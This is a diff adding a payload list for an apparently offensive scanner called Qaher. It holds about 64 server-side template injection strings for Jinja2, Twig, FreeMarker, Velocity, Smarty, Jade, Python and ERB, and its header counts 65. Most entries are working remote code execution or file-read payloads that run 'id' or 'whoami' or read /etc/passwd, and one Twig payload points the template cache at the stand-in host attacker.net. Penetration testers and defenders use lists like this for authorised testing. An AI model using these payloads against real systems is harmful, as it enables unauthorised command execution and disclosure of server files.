@@ -1,0 +1,91 @@
+# ======================================================
+# SSTI Payloads - Server-Side Template Injection
+# Description: Template injection payloads for Jinja2, Twig, FreeMarker, Velocity, Smarty, Jade, Python, ERB
+# Count: 65 payloads
+# Usage: qaher -target URL -payload payloads/ssti.txt -type ssti
+# Author: Qaher (قاهر) - Al-Wahsh-Lab | Palestine
+# ======================================================
+# Format: payload|engine|type|severity
+
+# ========== Jinja2 (15) ==========
+{{7*7}}|jinja2|test|medium
+{{7*'7'}}|jinja2|test_string|medium
+{{config}}|jinja2|config_leak|high
+{{self}}|jinja2|self_ref|medium
+{{request}}|jinja2|request|medium
+{{''.__class__.__mro__}}|jinja2|mro_discovery|high
+{{''.__class__.__mro__[1].__subclasses__()}}|jinja2|subclasses|critical
+{{''.__class__.__mro__[2].__subclasses__()}}|jinja2|subclasses_alt|critical
+{{''.__class__.__mro__[2].__subclasses__()[40]('/etc/passwd').read()}}|jinja2|file_read|critical
+{{config.__class__.__init__.__globals__['os'].popen('id').read()}}|jinja2|rce|critical
+{{config.__class__.__init__.__globals__['os'].popen('whoami').read()}}|jinja2|rce_whoami|critical
+{{config.__class__.__init__.__globals__['__builtins__']['__import__']('os').popen('id').read()}}|jinja2|rce_builtins|critical
+{{lipsum.__globals__.os.popen('id').read()}}|jinja2|lipsum_rce|critical
+{{cycler.__init__.__globals__.os.popen('id').read()}}|jinja2|cycler_rce|critical
+{{joiner.__init__.__globals__.os.popen('id').read()}}|jinja2|joiner_rce|critical
+
+# ========== Twig (10) ==========
+{{7*7}}|twig|test|medium
+{{7*'7'}}|twig|test_string|medium
+{{_self.env.registerUndefinedFilterCallback("exec")}}{{_self.env.getFilter("id")}}|twig|rce_exec|critical
+{{_self.env.registerUndefinedFilterCallback("system")}}{{_self.env.getFilter("id")}}|twig|rce_system|critical
+{{_self.env.setCache('ftp://attacker.net:2121')}}{{_self.env.loadTemplate('test')}}|twig|ssrf|critical
+{{app.environment}}{%set a='a'%}{{a}}|twig|env_leak|medium
+{{dump(app)}}|twig|app_dump|high
+{{app.request.server.all|join(',')}}|twig|server_vars|high
+{{_self.env.registerUndefinedFilterCallback("exec")}}{{_self.env.getFilter("cat /etc/passwd")}}|twig|rce_file|critical
+{%set s=__construct.__construct__%}{{s}}|twig|construct|medium
+
+# ========== FreeMarker (10) ==========
+${7*7}|freemarker|test|medium
+${7*'7'}|freemarker|test_string|medium
+<#assign ex="freemarker.template.utility.Execute"?new()>${ex("id")}|freemarker|rce|critical
+<#assign ex="freemarker.template.utility.Execute"?new()>${ex("cat /etc/passwd")}|freemarker|rce_file|critical
+${"freemarker.template.utility.Execute"?new()("id")}|freemarker|rce_direct|critical
+<#assign is=object?api?string?replace(">","|")?split("|")?reverse?first?replace("free","")?lower_case?cap_first>${is}|freemarker|reflection|high
+${product.getRequest().getSession().getServletContext().getRealPath("/")}|freemarker|path_leak|high
+${springMacroRequestContext.getRequestUri()}|freemarker|spring_leak|medium
+<#assign class=object?api?string?replace(">","")?split(" ")?last?split(".")?first>${class?api}|freemarker|class_leak|high
+<#assign a="freemarker.template.utility.Execute"?new()>${a("whoami")}|freemarker|rce_variable|critical
+
+# ========== Velocity (5) ==========
+#set($x=7*7)$x|velocity|test|medium
+#set($e="eval")$e.getClass().forName("java.lang.Runtime").getMethod("exec","java.lang.String")|velocity|rce_reflect|critical
+#set($x=7*7)#if($x==49)YES#{else}NO#end|velocity|conditional|medium
+#set($run=$class.forName("java.lang.Runtime").getRuntime().exec("id"))$run|velocity|rce_exec|critical
+#set($str=$class.inspect($page.getClass().forName("java.lang.Runtime").getRuntime().exec("cat /etc/passwd")))|velocity|rce_file|critical
+
+# ========== Smarty (5) ==========
+{7*7}|smarty|test|medium
+{$smarty.version}|smarty|version_leak|medium
+{php}echo shell_exec('id');{/php}|smarty|rce|critical
+{literal}literal text{/literal}|smarty|literal|low
+{assign var=a value='id'}{php}echo shell_exec($a);{/php}|smarty|rce_var|critical
+
+# ========== Jade/Pug (5) ==========
+#{7*7}|jade|test|medium
+!{7*7}|jade|test_unesc|medium
+#{(new java.lang.ProcessBuilder('id')).start()}|jade|rce|critical
+-var x=7*7;|jade|var_test|medium
+!{function(){return 'test'}()}|jade|func_exec|high
+
+# ========== Python General (5) ==========
+{{''.__class__.__mro__[2].__subclasses__()}}|python|subclasses|critical
+{{''.__class__.__bases__[0].__subclasses__()}}|python|bases_sub|critical
+{{request.application.__globals__.__builtins__.__import__('os').popen('id').read()}}|python|flask_rce|critical
+{{get_flashed_messages.__globals__.__builtins__.open("/etc/passwd").read()}}|python|flask_read|critical
+{{url_for.__globals__['os'].popen('id').read()}}|python|flask_urlfor|critical
+
+# ========== ERB/Ruby (5) ==========
+<%= 7*7 %>|erb|test|medium
+<%= system("id") %>|erb|rce|critical
+<%= File.open('/etc/passwd').read %>|erb|file_read|critical
+<%= `id` %>|erb|rce_backtick|critical
+<%= IO.popen("id").read() %>|erb|rce_iopopen|critical
+
+# ========== Additional (5) ==========
+{{}}.getClass().forName('java.lang.Runtime').getMethod('exec',''.getClass()).invoke(....)|ssti|java_general|critical
+${{7*7}}|ssti|general_test|medium
+#{{7*7}}|ssti|comment_test|medium
+*{{7*7}}|ssti|markdown_test|medium
+{%print(7*7)%}|ssti|block_test|medium
